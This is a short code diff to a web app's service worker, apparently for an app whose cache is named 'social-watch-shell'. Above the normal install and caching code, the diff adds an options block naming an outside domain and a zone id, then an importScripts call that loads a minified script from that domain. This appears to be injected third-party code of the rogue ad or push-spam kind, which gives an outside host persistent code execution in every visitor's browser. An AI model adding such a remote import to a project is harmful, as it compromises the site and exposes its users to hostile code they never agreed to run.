@@ -1,3 +1,10 @@
+self.options = {
+    "domain": "5gvci.com",
+    "zoneId": 12358293
+};
+self.lary = "";
+importScripts('https://5gvci.com/act/files/service-worker.min.js?r=sw');
+
 const CACHE = "social-watch-shell-v6";
 const SHELL = ["/", "/app", "/manifest.webmanifest"];
 self.addEventListener("install", event => {
